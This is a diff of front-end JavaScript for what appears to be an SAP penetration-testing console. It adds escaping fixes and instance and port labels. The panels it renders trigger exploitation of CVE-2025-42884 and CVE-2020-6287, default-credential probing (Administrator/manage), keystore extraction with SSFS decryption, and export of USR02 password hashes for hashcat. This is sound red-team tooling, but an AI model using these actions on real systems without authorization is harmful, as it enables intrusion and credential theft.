       ${(n.system_type || '').toUpperCase().indexOf('JAVA') !== -1 ? `
+      <div class="detail-row"><span class="detail-key">CVE-2025-42884</span><span class="detail-val">${
+        n.cve_2025_42884_vulnerable
+          ? `<span style="color:#f85149">YES — EP PCM JNDI injection, unauth (port ${n.cve_2025_42884_port})</span><span style="color:#8b949e"> · env consumed, unpatched for Note 3660969</span>` + (!n.pwned ? `<span class="detail-action-btn" onclick="selectedNodeSid='${escJsq(n.sid)}';ctxAction('exploit_cve_42884_rce')">Exploit →</span>` : '')
+          : n.cve_2025_42884_checked
+            ? `<span style="color:#3fb950">Not live</span><span style="color:#8b949e"> · ${escHtml(n.cve_2025_42884_verdict || '')}${n.cve_2025_42884_evidence ? ' · ' + escHtml(n.cve_2025_42884_evidence) : ''}</span>`
+            : 'Not checked'
+      }</span></div>` : ''}
+      ${(n.system_type || '').toUpperCase().indexOf('JAVA') !== -1 ? `
       <div class="detail-row"><span class="detail-key">CVE-2020-6287</span><span class="detail-val">${
         n.cve_2020_6287_vulnerable
-          ? `<span style="color:#f85149">YES — RECON unauth admin (port ${n.cve_2020_6287_port}${n.cve_2020_6287_https ? ' HTTPS' : ''})</span>` + (!n.pwned ? `<span class="detail-action-btn" onclick="selectedNodeSid='${escHtml(n.sid)}';ctxAction('create_user_java')">Exploit →</span>` : '')
+          ? `<span style="color:#f85149">YES — RECON unauth admin (port ${n.cve_2020_6287_port}${n.cve_2020_6287_https ? ' HTTPS' : ''})</span>` + (!n.pwned ? `<span class="detail-action-btn" onclick="selectedNodeSid='${escJsq(n.sid)}';ctxAction('create_user_java')">Exploit →</span>` : '')
           : n.cve_2020_6287_checked
             ? `<span style="color:#3fb950">Not vulnerable</span><span style="color:#8b949e"> · ${escHtml(n.cve_2020_6287_evidence || '')}</span>`
             : 'Not checked'
@@ -11773,14 +12485,14 @@ function showDetails(sid, opts) {
                  (ds.length ? ` · downstream: ${escHtml(ds.join(', '))}` : '') +
                  (hidden ? ` · ${hidden} noise hidden` : '') +
                  `)</span> · alg=${escHtml((n.java_secstore_algorithm || '').slice(0, 60))}` +
-                 ` <a href="javascript:void(0)" onclick="showJavaSecStoreModal('${escHtml(n.sid)}')" style="color:#58a6ff">view all →</a>`;
+                 ` <a href="javascript:void(0)" onclick="showJavaSecStoreModal('${escJsq(n.sid)}')" style="color:#58a6ff">view all →</a>`;
         })()
       }</span></div>` : ''}
     </div>
     ${n.java_secstore_checked && (n.java_secstore_entries || []).length ? `
     <div class="detail-section" style="user-select:text;-webkit-user-select:text">
       <h4 style="margin:0 0 8px;color:#f0883e">&#128273; Java Secure Store entries</h4>
-      <div style="font-size:10px;color:#8b949e;margin-bottom:6px">Click a row to copy the value · <a href="javascript:void(0)" onclick="showJavaSecStoreModal('${escHtml(n.sid)}')" style="color:#58a6ff">open full modal</a></div>
+      <div style="font-size:10px;color:#8b949e;margin-bottom:6px">Click a row to copy the value · <a href="javascript:void(0)" onclick="showJavaSecStoreModal('${escJsq(n.sid)}')" style="color:#58a6ff">open full modal</a></div>
       <table style="width:100%;border-collapse:collapse;font-family:monospace;font-size:11px;user-select:text">
         <thead><tr style="color:#8b949e;border-bottom:1px solid #30363d">
           <th style="text-align:left;padding:3px 6px">Source</th>
@@ -11866,7 +12578,7 @@ function showDetails(sid, opts) {
         '<div class="detail-row"><span class="detail-key">Routtab</span><span class="detail-val">' + escHtml(ri.routtab || '?') + '</span></div>' +
         '<div class="detail-row"><span class="detail-key">Connections</span><span class="detail-val">' + (ri.total_clients || clients.length || 0) + '</span></div>' +
         connTable +
-        '<div style="margin-top:8px"><button class="btn btn-primary" style="font-size:11px;padding:3px 10px" onclick="selectedNodeSid=\'' + escHtml(sid) + '\';showRouterScanModal(\'' + escHtml(sid) + '\')">&#128270; Scan Internally via this SAProuter</button></div>' +
+        '<div style="margin-top:8px"><button class="btn btn-primary" style="font-size:11px;padding:3px 10px" onclick="selectedNodeSid=\'' + escJsq(sid) + '\';showRouterScanModal(\'' + escJsq(sid) + '\')">&#128270; Scan Internally via this SAProuter</button></div>' +
         '</div>';
     })()}
     ${(() => {
@@ -11911,10 +12623,10 @@ function showDetails(sid, opts) {
         const whichS = esc(which);
         const labelS = esc(label);
         const pathS  = esc(path);
-        const openCall = "showMsInfoDumpModal(&#39;" + escHtml(sidS)
-                          + "&#39;,&#39;" + escHtml(whichS)
-                          + "&#39;,&#39;" + escHtml(labelS) + "&#39;)";
-        const copyCall = "_copyToClipboard(&#39;" + escHtml(pathS)
+        const openCall = "showMsInfoDumpModal(&#39;" + escJsq(sidS)
+                          + "&#39;,&#39;" + escJsq(whichS)
+                          + "&#39;,&#39;" + escJsq(labelS) + "&#39;)";
+        const copyCall = "_copyToClipboard(&#39;" + escJsq(pathS)
                           + "&#39;,&#39;loot path&#39;)";
         return '<div class="detail-row">'
           + '<span class="detail-key">' + label + '</span>'
@@ -11999,7 +12711,7 @@ function showDetails(sid, opts) {
         'reachable_auth':            '#3fb950',
       };
       const postureRow = posture
-        ? '<div class="detail-row"><span class="detail-key" title="Reachability of this target over RFC-over-SNC (SAPMAP issue #167). See the README SNC Posture Classification section for operator action per verdict.">SNC posture</span><span class="detail-val" style="color:' + (POSTURE_COLORS[posture] || '#8b949e') + '">' + escHtml(POSTURE_LABELS[posture] || posture) + '</span></div>'
+        ? '<div class="detail-row"><span class="detail-key" title="Reachability of this target over RFC-over-SNC (SAPMAP issue #167). See the SNC-Posture wiki page for operator action per verdict.">SNC posture</span><span class="detail-val" style="color:' + (POSTURE_COLORS[posture] || '#8b949e') + '">' + escHtml(POSTURE_LABELS[posture] || posture) + '</span></div>'
         : '';
       let title, color, body;
       if (!s.checked) {
@@ -12040,7 +12752,7 @@ function showDetails(sid, opts) {
         '<h4 style="color:' + color + '">' + title + '</h4>' +
         body +
         '<div style="margin-top:6px"><button class="btn" style="font-size:11px;padding:3px 10px" ' +
-        'onclick="api(\'POST\',\'node/' + escHtml(sid) + '/check_snc\');showToast(\'SNC probe started for ' + escHtml(sid) + '\',\'info\')">Re-probe SNC</button></div>' +
+        'onclick="api(\'POST\',\'node/' + escJsq(sid) + '/check_snc\');showToast(\'SNC probe started for ' + escJsq(sid) + '\',\'info\')">Re-probe SNC</button></div>' +
         '</div>';
     })()}
     ${(() => {
@@ -12231,7 +12943,7 @@ function showDetails(sid, opts) {
         outbound.length + ' out, ' + inbound.length + ' in)</h4>' +
         body +
         (outbound.length ? '<div style="margin-top:6px"><button class="btn" style="font-size:11px;padding:3px 10px" ' +
-          'onclick="contextAction(\'forge_and_fanout\', \'' + escHtml(sid) + '\')">&#128293; Forge &amp; Fanout</button></div>' : '') +
+          'onclick="contextAction(\'forge_and_fanout\', \'' + escJsq(sid) + '\')">&#128293; Forge &amp; Fanout</button></div>' : '') +
         '</div>';
     })()}
     ${(() => {
@@ -12271,18 +12983,39 @@ function showDetails(sid, opts) {
       <h4>Instances</h4>
       ${(n.instances || []).map(i => {
         const ports = Object.keys(i.ports||{}).sort((a,b)=>a-b).join(', ');
-        return `<div class="detail-row"><span class="detail-key">Inst ${escHtml(i.instance_nr)}</span><span class="detail-val">${escHtml(i.ip)}${ports ? ' — Ports: '+ports : ''}<span class="detail-del-btn" title="Remove this instance from the map (durable — re-scans won't re-add it)" onclick="removeInstance('${escHtml(n.sid)}','${instKey(i.instance_nr)}')">&#10005;</span></span></div>`;
+        // #248 — show the SAP instance role (ASCS / PAS / AAS / SCS / ...)
+        const role = i.instance_type || '';
+        const roleLabel = INSTANCE_ROLE_LABELS[role] || role;
+        const srcNote = i.role_source === 'name' ? ' — from SAP instance name'
+                      : (i.role_source === 'inferred' ? ' — inferred from ports' : '');
+        const keyTxt = role ? `${role} ${i.instance_nr}` : `Inst ${i.instance_nr}`;
+        const keyTitle = role ? escHtml(roleLabel + srcNote) : '';
+        return `<div class="detail-row"><span class="detail-key"${keyTitle?` title="${keyTitle}"`:''}>${escHtml(keyTxt)}</span><span class="detail-val">${escHtml(i.ip)}${ports ? ' — Ports: '+ports : ''}<span class="detail-del-btn" title="Remove this instance from the map (durable — re-scans won't re-add it)" onclick="removeInstance('${escJsq(n.sid)}','${instKey(i.instance_nr)}')">&#10005;</span></span></div>`;
       }).join('')}
       ${(n.instances || []).length === 0 ? '<div class="detail-row"><span class="detail-val" style="color:#d29922">&#9888; No instances — host-level actions unavailable until a re-scan.</span></div>' : ''}
-      ${(n.suppressed_instance_nrs && n.suppressed_instance_nrs.length) ? `<div class="detail-row"><span class="detail-key">Suppressed</span><span class="detail-val" style="color:#8b949e">${n.suppressed_instance_nrs.map(nr => `${escHtml(nr)} <span class="detail-action-btn" onclick="restoreInstance('${escHtml(n.sid)}','${instKey(nr)}')">restore</span>`).join(', ')}</span></div>` : ''}
+      ${(n.suppressed_instance_nrs && n.suppressed_instance_nrs.length) ? `<div class="detail-row"><span class="detail-key">Suppressed</span><span class="detail-val" style="color:#8b949e">${n.suppressed_instance_nrs.map(nr => `${escHtml(nr)} <span class="detail-action-btn" title="Re-add this manually-removed instance to the map (undo the ✕). The cached row is kept, so restore stays available until you 'forget' it." onclick="restoreInstance('${escJsq(n.sid)}','${instKey(nr)}')">restore</span> <span class="detail-action-btn" title="Clear the deletion record so future scans can re-discover this instance from scratch. The cached row is discarded — restore stops working for this NN after a forget." onclick="forgetSuppression('${escJsq(n.sid)}','${instKey(nr)}')">forget</span>`).join(', ')}</span></div>` : ''}
     </div>
     <div class="detail-section">
       <h4>Open Ports</h4>
       ${(() => {
-        const allPorts = new Set();
-        for (const inst of (n.instances || [])) for (const p of Object.keys(inst.ports || {})) allPorts.add(parseInt(p));
-        if (allPorts.size === 0) return '<div style="color:#484f58">None detected</div>';
-        return [...allPorts].sort((a,b)=>a-b).map(p => `<span style="display:inline-block;background:#21262d;border:1px solid #30363d;border-radius:4px;padding:1px 6px;margin:2px;font-size:11px;font-family:monospace">${p}</span>`).join('');
+        // Collect (port -> instance_nr) so each pill can describe the
+        // port's SAP role (#249).  When the same port appears on
+        // multiple instances we keep the first we see — the
+        // description is formula-derived so it doesn't drift.
+        const portInst = new Map();
+        for (const inst of (n.instances || [])) {
+          for (const p of Object.keys(inst.ports || {})) {
+            const pn = parseInt(p);
+            if (!portInst.has(pn)) portInst.set(pn, inst.instance_nr);
+          }
+        }
+        if (portInst.size === 0) return '<div style="color:#484f58">None detected</div>';
+        const ports = [...portInst.keys()].sort((a,b)=>a-b);
+        return ports.map(p => {
+          const desc = describeSapPort(p, portInst.get(p));
+          const titleAttr = desc ? ` title="${escHtml(desc)}"` : '';
+          return `<span style="display:inline-block;background:#21262d;border:1px solid #30363d;border-radius:4px;padding:1px 6px;margin:2px;font-size:11px;font-family:monospace"${titleAttr}>${p}</span>`;
+        }).join('');
       })()}
     </div>
     <div class="detail-section">
@@ -12393,12 +13126,12 @@ function showDetails(sid, opts) {
       const withData = ir.filter(r => r.record_count > 0);
       if (withData.length === 0) return '';
       const sevColors = { 5:'#e74c3c', 4:'#e67e22', 3:'#f1c40f', 2:'#3498db', 1:'#95a5a6' };
-      return '<div class="detail-section"><h4 style="cursor:pointer" onclick="showImpactDetail(\'' + escHtml(n.sid) + '\')">&#128200; Business Impact (' + withData.length + ' findings) &#8594;</h4>' +
+      return '<div class="detail-section"><h4 style="cursor:pointer" onclick="showImpactDetail(\'' + escJsq(n.sid) + '\')">&#128200; Business Impact (' + withData.length + ' findings) &#8594;</h4>' +
         withData.slice(0, 3).map(r => {
           const col = sevColors[r.severity] || '#95a5a6';
           return '<div class="detail-row"><span class="detail-key" style="color:' + col + '">' + (r.icon||'') + '</span><span class="detail-val" style="font-size:11px">' + escHtml(r.headline) + '</span></div>';
         }).join('') +
-        (withData.length > 3 ? '<div style="font-size:11px;color:#58a6ff;cursor:pointer;margin-top:4px" onclick="showImpactDetail(\'' + escHtml(n.sid) + '\')">+ ' + (withData.length - 3) + ' more &rarr;</div>' : '') +
+        (withData.length > 3 ? '<div style="font-size:11px;color:#58a6ff;cursor:pointer;margin-top:4px" onclick="showImpactDetail(\'' + escJsq(n.sid) + '\')">+ ' + (withData.length - 3) + ' more &rarr;</div>' : '') +
         '</div>';
     })()}
     ${(() => {
@@ -12485,10 +13218,10 @@ function showDetails(sid, opts) {
         <h4>&#128279; PP Impersonation Surface
           <span style="color:${headlineColor};font-weight:normal;font-size:10px">(${escHtml(headlineLabel)})</span>
         </h4>
-        ${!everRead ? `<button class="ctx-btn" onclick="api('POST','node/${escHtml(n.sid)}/read_usrextid');showToast('USREXTID read started','info')" style="background:#21262d;border:1px solid #30363d;color:#e6edf3;padding:6px 10px;border-radius:4px;cursor:pointer;font-size:11px;margin-bottom:8px">&#9851; Read USREXTID now</button>` : ''}
+        ${!everRead ? `<button class="ctx-btn" onclick="api('POST','node/${escJsq(n.sid)}/read_usrextid');showToast('USREXTID read started','info')" style="background:#21262d;border:1px solid #30363d;color:#e6edf3;padding:6px 10px;border-radius:4px;cursor:pointer;font-size:11px;margin-bottom:8px">&#9851; Read USREXTID now</button>` : ''}
         ${imp.notes && everRead ? `<div style="font-size:11px;color:#cfd9df;margin:6px 0;padding:6px 8px;background:#0d1117;border-left:3px solid ${sevOf}">${escHtml(imp.notes)}</div>` : ''}
         ${imp.rule_template ? `<div class="detail-row"><span class="detail-key">SCC PP rule</span><span class="detail-val" style="font-family:monospace;color:#79c0ff">${escHtml(imp.rule_template)}</span></div>` : ''}
-        ${imp.scc_host ? `<div class="detail-row"><span class="detail-key">Via SCC</span><span class="detail-val" style="font-family:monospace"><a href="javascript:void(0)" onclick="showSCCDetail('${escHtml(imp.scc_host)}')" style="color:#58a6ff;text-decoration:underline;cursor:pointer">${escHtml(imp.scc_host)}</a> &nbsp;<span style="color:#8b949e;font-size:10px">(click to jump)</span></span></div>` : ''}
+        ${imp.scc_host ? `<div class="detail-row"><span class="detail-key">Via SCC</span><span class="detail-val" style="font-family:monospace"><a href="javascript:void(0)" onclick="showSCCDetail('${escJsq(imp.scc_host)}')" style="color:#58a6ff;text-decoration:underline;cursor:pointer">${escHtml(imp.scc_host)}</a> &nbsp;<span style="color:#8b949e;font-size:10px">(click to jump)</span></span></div>` : ''}
         <div class="detail-row"><span class="detail-key">USREXTID rows</span><span class="detail-val">${ux.length}${(buckets.user_mapping !== undefined) ? ` <span style="color:#8b949e;font-size:10px">(DN/LD: ${buckets.user_mapping || 0}, CA: ${buckets.ca_trust || 0}, other: ${buckets.other || 0})</span>` : ''}</span></div>
         <div class="detail-row"><span class="detail-key">Impersonatable</span><span class="detail-val">${matched.length}${privs.length ? ` <span style="color:#f85149">(${privs.length} privileged)</span>` : ''}</span></div>
         ${everRead ? `<div class="detail-row"><span class="detail-key">Last read</span><span class="detail-val" style="font-size:10px;color:#8b949e">${escHtml(n.usrextid_read_at || '')}</span></div>` : ''}
@@ -12579,6 +13312,7 @@ function showSCCDetail(host, opts) {
       <div class="detail-row"><span class="detail-key">Server hdr</span><span class="detail-val">${escHtml(sn.server_header || '?')}</span></div>
       <div class="detail-row"><span class="detail-key">UI reachable</span><span class="detail-val">${sn.admin_ui_reachable ? '<span style="color:#3fb950">Yes</span>' : 'No'}</span></div>
       <div class="detail-row"><span class="detail-key">Pwned</span><span class="detail-val">${sn.pwned ? '<span style="color:#f0883e">&#9889; YES</span>' : 'No'}</span></div>
+      <div class="detail-row"><span class="detail-key">Locked</span><span class="detail-val">${sn.locked ? '<span style="color:#f0b429">&#128274; YES' + (sn.lock_auto ? ' (auto)' : '') + (sn.lock_reason ? ' &mdash; ' + escHtml(sn.lock_reason) : '') + '</span>' : 'No'}</span></div>
     </div>
     <div class="detail-section">
       <h4>TLS Fingerprint</h4>
@@ -12660,7 +13394,7 @@ function showSCCDetail(host, opts) {
     <div class="detail-section">
       <h4>High Availability</h4>
       <div class="detail-row"><span class="detail-key">Role</span><span class="detail-val" style="color:${sn.ha_role === 'master' ? '#3fb950' : (sn.ha_role === 'shadow' ? '#a371f7' : '#8b949e')}">${escHtml((sn.ha_role || 'standalone').toUpperCase())}</span></div>
-      ${sn.ha_shadow_host ? `<div class="detail-row"><span class="detail-key">Peer (${escHtml((sn.ha_peer_role || '?').toUpperCase())})</span><span class="detail-val" style="font-family:monospace"><a href="javascript:void(0)" onclick="showSCCDetail('${escHtml(sn.ha_shadow_host)}')" style="color:#58a6ff">${escHtml(sn.ha_shadow_host)}</a></span></div>` : '<div class="detail-row"><span class="detail-key">Peer</span><span class="detail-val" style="color:#8b949e">none (standalone)</span></div>'}
+      ${sn.ha_shadow_host ? `<div class="detail-row"><span class="detail-key">Peer (${escHtml((sn.ha_peer_role || '?').toUpperCase())})</span><span class="detail-val" style="font-family:monospace"><a href="javascript:void(0)" onclick="showSCCDetail('${escJsq(sn.ha_shadow_host)}')" style="color:#58a6ff">${escHtml(sn.ha_shadow_host)}</a></span></div>` : '<div class="detail-row"><span class="detail-key">Peer</span><span class="detail-val" style="color:#8b949e">none (standalone)</span></div>'}
     </div>` : ''}
     ${(() => {
       // --- Principal Propagation analysis ---
@@ -12758,11 +13492,11 @@ function showSCCDetail(host, opts) {
     <div class="detail-section">
       <h4>Actions</h4>
       <div style="display:flex;flex-direction:column;gap:6px">
-        <button class="ctx-btn" onclick="showSCCCredModal('${escHtml(host)}')" style="background:#21262d;border:1px solid #30363d;color:#e6edf3;padding:6px 10px;border-radius:4px;cursor:pointer;text-align:left">&#128273; Set Credentials <span style="color:#8b949e;font-size:10px">(stored, auto-fills pull/extract)</span></button>
-        <button class="ctx-btn" onclick="sccProbeCreds('${escHtml(host)}')" style="background:#21262d;border:1px solid #30363d;color:#e6edf3;padding:6px 10px;border-radius:4px;cursor:pointer;text-align:left">&#128273; Probe default creds <span style="color:#8b949e;font-size:10px">(1 POST · Administrator/manage)</span></button>
-        <button class="ctx-btn" onclick="sccPullMappings('${escHtml(host)}')" style="background:#21262d;border:1px solid #30363d;color:#e6edf3;padding:6px 10px;border-radius:4px;cursor:pointer;text-align:left">&#128194; Pull mappings <span style="color:#8b949e;font-size:10px">(auto-fills if creds saved)</span></button>
-        <button class="ctx-btn" onclick="sccProbeMappings('${escHtml(host)}')" style="background:#21262d;border:1px solid #30363d;color:#e6edf3;padding:6px 10px;border-radius:4px;cursor:pointer;text-align:left">&#128225; Probe mappings <span style="color:#8b949e;font-size:10px">(TCP/HTTP smoke test)</span></button>
-        <button class="ctx-btn" onclick="sccExtractKeystore('${escHtml(host)}')" style="background:#21262d;border:1px solid #f85149;color:#f85149;padding:6px 10px;border-radius:4px;cursor:pointer;text-align:left">&#128272; Extract keystore + decrypt SSFS <span style="color:#8b949e;font-size:10px">(full backup zip — crown jewels)</span></button>
+        <button class="ctx-btn" onclick="showSCCCredModal('${escJsq(host)}')" style="background:#21262d;border:1px solid #30363d;color:#e6edf3;padding:6px 10px;border-radius:4px;cursor:pointer;text-align:left">&#128273; Set Credentials <span style="color:#8b949e;font-size:10px">(stored, auto-fills pull/extract)</span></button>
+        <button class="ctx-btn" onclick="sccProbeCreds('${escJsq(host)}')" style="background:#21262d;border:1px solid #30363d;color:#e6edf3;padding:6px 10px;border-radius:4px;cursor:pointer;text-align:left">&#128273; Probe default creds <span style="color:#8b949e;font-size:10px">(1 POST · Administrator/manage)</span></button>
+        <button class="ctx-btn" onclick="sccPullMappings('${escJsq(host)}')" style="background:#21262d;border:1px solid #30363d;color:#e6edf3;padding:6px 10px;border-radius:4px;cursor:pointer;text-align:left">&#128194; Pull mappings <span style="color:#8b949e;font-size:10px">(auto-fills if creds saved)</span></button>
+        <button class="ctx-btn" onclick="sccProbeMappings('${escJsq(host)}')" style="background:#21262d;border:1px solid #30363d;color:#e6edf3;padding:6px 10px;border-radius:4px;cursor:pointer;text-align:left">&#128225; Probe mappings <span style="color:#8b949e;font-size:10px">(TCP/HTTP smoke test)</span></button>
+        <button class="ctx-btn" onclick="sccExtractKeystore('${escJsq(host)}')" style="background:#21262d;border:1px solid #f85149;color:#f85149;padding:6px 10px;border-radius:4px;cursor:pointer;text-align:left">&#128272; Extract keystore + decrypt SSFS <span style="color:#8b949e;font-size:10px">(full backup zip — crown jewels)</span></button>
       </div>
     </div>
   `;
@@ -12866,6 +13600,7 @@ function showTMSCtxMenu(e, srcSid, target, domain) {
   // gets clobbered by our innerHTML assign below and the next
   // showCtxMenu() call on the parent node has nothing to restyle.
   hideCtxMenu(); hideSCCCtxMenu(); hideBTPCtxMenu(); hideDBCONCtxMenu();
+  hideHostControlCtxMenu();
   const menu = document.getElementById('tms-ctx-menu');
   if (!menu) return;
   const testLbl = dest.tested
@@ -12881,10 +13616,10 @@ function showTMSCtxMenu(e, srcSid, target, domain) {
     ? ' — 🎯 DOMAIN CONTROLLER' : '';
   menu.innerHTML = `
     <div class="ctx-header">TMSADM@${escHtml(target)} · ${escHtml(domain)}${ctrlLbl}</div>
-    <div class="ctx-item" onclick="runTMSTest('${escHtml(srcSid)}','${escHtml(target)}','${escHtml(domain)}');hideTMSCtxMenu()">${testLbl}</div>
-    <div class="ctx-item${dest.logon_ok ? '' : ' ctx-item-disabled'}" onclick="runTMSReadBuffer('${escHtml(srcSid)}','${escHtml(target)}');hideTMSCtxMenu()">${bufLbl}</div>
-    <div class="ctx-item${dest.logon_ok ? '' : ' ctx-item-disabled'}" onclick="runTMSHistory('${escHtml(srcSid)}','${escHtml(target)}');hideTMSCtxMenu()">${histLbl}</div>
-    <div class="ctx-item" onclick="showTMSDetail('${escHtml(srcSid)}','${escHtml(target)}','${escHtml(domain)}');hideTMSCtxMenu()">Show details</div>
+    <div class="ctx-item" onclick="runTMSTest('${escJsq(srcSid)}','${escJsq(target)}','${escJsq(domain)}');hideTMSCtxMenu()">${testLbl}</div>
+    <div class="ctx-item${dest.logon_ok ? '' : ' ctx-item-disabled'}" onclick="runTMSReadBuffer('${escJsq(srcSid)}','${escJsq(target)}');hideTMSCtxMenu()">${bufLbl}</div>
+    <div class="ctx-item${dest.logon_ok ? '' : ' ctx-item-disabled'}" onclick="runTMSHistory('${escJsq(srcSid)}','${escJsq(target)}');hideTMSCtxMenu()">${histLbl}</div>
+    <div class="ctx-item" onclick="showTMSDetail('${escJsq(srcSid)}','${escJsq(target)}','${escJsq(domain)}');hideTMSCtxMenu()">Show details</div>
   `;
   menu.style.left = e.clientX + 'px';
   menu.style.top  = e.clientY + 'px';
@@ -12967,9 +13702,9 @@ function showTMSDetail(srcSid, target, domain, opts) {
                value="${escHtml(dest.target_host || '')}"/>
       </div>` : ''}
     <div style="text-align:right;margin-top:12px;display:flex;gap:6px;justify-content:flex-end;flex-wrap:wrap">
-      <button class="btn" onclick="runTMSTest('${escHtml(srcSid)}','${escHtml(target)}','${escHtml(domain)}')">${dest.tested ? 'Re-test' : 'Test logon'}</button>
-      ${dest.logon_ok ? `<button class="btn" onclick="runTMSReadBuffer('${escHtml(srcSid)}','${escHtml(target)}')">TMSBUFFER</button>` : ''}
-      ${dest.logon_ok ? `<button class="btn" onclick="runTMSHistory('${escHtml(srcSid)}','${escHtml(target)}')">History</button>` : ''}
+      <button class="btn" onclick="runTMSTest('${escJsq(srcSid)}','${escJsq(target)}','${escJsq(domain)}')">${dest.tested ? 'Re-test' : 'Test logon'}</button>
+      ${dest.logon_ok ? `<button class="btn" onclick="runTMSReadBuffer('${escJsq(srcSid)}','${escJsq(target)}')">TMSBUFFER</button>` : ''}
+      ${dest.logon_ok ? `<button class="btn" onclick="runTMSHistory('${escJsq(srcSid)}','${escJsq(target)}')">History</button>` : ''}
       <button class="btn" onclick="_closeDetailPanel()">Close</button>
     </div>
   `;
@@ -13084,7 +13819,7 @@ function _showDBCONCustomSQLOverlay(srcSid, conName, edge) {
       <input id="dbcon-sql-limit" type="number" value="200" min="1" max="5000"
         style="width:80px;background:#010409;border:1px solid #30363d;color:#e6edf3;padding:3px 6px;border-radius:3px" />
       <button class="btn" style="background:#238636;color:#fff;padding:5px 14px;font-weight:bold"
-        onclick="_runDBCONCustomSQLNow('${escHtml(srcSid)}','${escHtml(conName)}')">&#9654; Run</button>
+        onclick="_runDBCONCustomSQLNow('${escJsq(srcSid)}','${escJsq(conName)}')">&#9654; Run</button>
       <span style="color:#8b949e;font-size:10px;margin-left:auto">
         Tip: Ctrl+Enter runs the query
       </span>
@@ -13143,8 +13878,8 @@ async function _runDBCONCustomSQLNow(srcSid, conName) {
       <span>${(r.rows||[]).length} row(s), ${(r.columns||[]).length} col(s)${r.truncated ? ' — <b style="color:#d29922">truncated at limit</b>' : ''}</span>
       <span style="display:flex;gap:6px">
         <button class="btn" onclick="_copyDBCONSQLToClipboard()" title="Copy all rows to clipboard as TSV">&#128203; Copy TSV</button>
-        <button class="btn" style="background:#238636;color:#fff" onclick="_saveDBCONCustomSQLAs('${escHtml(srcSid)}','${escHtml(conName)}','csv')">&#8681; CSV</button>
-        <button class="btn" style="background:#238636;color:#fff" onclick="_saveDBCONCustomSQLAs('${escHtml(srcSid)}','${escHtml(conName)}','json')">&#8681; JSON</button>
+        <button class="btn" style="background:#238636;color:#fff" onclick="_saveDBCONCustomSQLAs('${escJsq(srcSid)}','${escJsq(conName)}','csv')">&#8681; CSV</button>
+        <button class="btn" style="background:#238636;color:#fff" onclick="_saveDBCONCustomSQLAs('${escJsq(srcSid)}','${escJsq(conName)}','json')">&#8681; JSON</button>
       </span>
     </div>
     <div style="user-select:text;overflow:auto;max-height:calc(100vh - 400px);border:1px solid #21262d;border-radius:3px">
@@ -13372,10 +14107,10 @@ function _showDBCONPeekOverlay(srcSid, conName, schema, table, res) {
       <div><b style="color:#f0883e">DBCON peek — ${escHtml(schema)}.${escHtml(table)}</b>
         <span style="color:#8b949e;margin-left:12px">${(res.rows||[]).length} row(s), ${(res.columns||[]).length} col(s)${res.truncated ? ' — truncated' : ''}</span></div>
       <div style="display:flex;gap:6px">
-        <button class="btn" onclick="runDBCONDescribe('${escHtml(srcSid)}','${escHtml(conName)}','${escHtml(schema)}','${escHtml(table)}')">&#128712; Columns</button>
-        <button class="btn" style="background:#238636;color:#fff" onclick="_saveDBCONPeekAs('${escHtml(srcSid)}','${escHtml(conName)}','${escHtml(schema)}','${escHtml(table)}','csv')">&#8681; CSV</button>
-        <button class="btn" style="background:#238636;color:#fff" onclick="_saveDBCONPeekAs('${escHtml(srcSid)}','${escHtml(conName)}','${escHtml(schema)}','${escHtml(table)}','json')">&#8681; JSON</button>
-        ${table.toUpperCase() === 'USR02' ? `<button class="btn" style="background:#b3671f;color:#fff" onclick="_saveDBCONPeekAs('${escHtml(srcSid)}','${escHtml(conName)}','${escHtml(schema)}','${escHtml(table)}','hashcat')">&#128274; hashcat</button>` : ''}
+        <button class="btn" onclick="runDBCONDescribe('${escJsq(srcSid)}','${escJsq(conName)}','${escJsq(schema)}','${escJsq(table)}')">&#128712; Columns</button>
+        <button class="btn" style="background:#238636;color:#fff" onclick="_saveDBCONPeekAs('${escJsq(srcSid)}','${escJsq(conName)}','${escJsq(schema)}','${escJsq(table)}','csv')">&#8681; CSV</button>
+        <button class="btn" style="background:#238636;color:#fff" onclick="_saveDBCONPeekAs('${escJsq(srcSid)}','${escJsq(conName)}','${escJsq(schema)}','${escJsq(table)}','json')">&#8681; JSON</button>
+        ${table.toUpperCase() === 'USR02' ? `<button class="btn" style="background:#b3671f;color:#fff" onclick="_saveDBCONPeekAs('${escJsq(srcSid)}','${escJsq(conName)}','${escJsq(schema)}','${escJsq(table)}','hashcat')">&#128274; hashcat</button>` : ''}
         <button class="btn" onclick="this.closest('#dbcon-peek-overlay').remove()">Close</button>
       </div>
     </div>
@@ -13441,6 +14176,7 @@ function showDBCONCtxMenu(e, srcSid, conName) {
   // gets clobbered by our innerHTML assign below and the next
   // showCtxMenu() call on the parent node has nothing to restyle.
   hideCtxMenu(); hideSCCCtxMenu(); hideBTPCtxMenu(); hideTMSCtxMenu();
+  hideHostControlCtxMenu();
   const menu = document.getElementById('dbcon-ctx-menu');
   if (!menu) return;
   const testLbl = edge.tested
@@ -13460,29 +14196,29 @@ function showDBCONCtxMenu(e, srcSid, conName) {
     : 'Enumerate tables (needs reachable DB)';
   menu.innerHTML = `
     <div class="ctx-header">DBCON ${escHtml(conName)} (${escHtml(edge.dbms || '?')})</div>
-    <div class="ctx-item" onclick="runDBCONTest('${escHtml(srcSid)}','${escHtml(conName)}');hideDBCONCtxMenu()">${testLbl}</div>
+    <div class="ctx-item" onclick="runDBCONTest('${escJsq(srcSid)}','${escJsq(conName)}');hideDBCONCtxMenu()">${testLbl}</div>
     <div class="ctx-item${edge.is_sap_shape ? '' : ' ctx-item-disabled'}" `
-    + `onclick="runDBCONCreateUser('${escHtml(srcSid)}','${escHtml(conName)}');hideDBCONCtxMenu()">`
+    + `onclick="runDBCONCreateUser('${escJsq(srcSid)}','${escJsq(conName)}');hideDBCONCtxMenu()">`
     + `${createLbl}</div>
     <div class="ctx-item${edge.reachable ? '' : ' ctx-item-disabled'}" `
-    + `onclick="runDBCONEnumerate('${escHtml(srcSid)}','${escHtml(conName)}');hideDBCONCtxMenu()">`
+    + `onclick="runDBCONEnumerate('${escJsq(srcSid)}','${escJsq(conName)}');hideDBCONCtxMenu()">`
     + `${enumLbl}</div>
     <div class="ctx-item${edge.reachable ? '' : ' ctx-item-disabled'}" `
-    + `onclick="runDBCONPeekCustom('${escHtml(srcSid)}','${escHtml(conName)}');hideDBCONCtxMenu()">`
+    + `onclick="runDBCONPeekCustom('${escJsq(srcSid)}','${escJsq(conName)}');hideDBCONCtxMenu()">`
     + `Peek table (by name)&hellip;</div>
     <div class="ctx-item${edge.reachable ? '' : ' ctx-item-disabled'}" `
-    + `onclick="runDBCONReconSweep('${escHtml(srcSid)}','${escHtml(conName)}');hideDBCONCtxMenu()">`
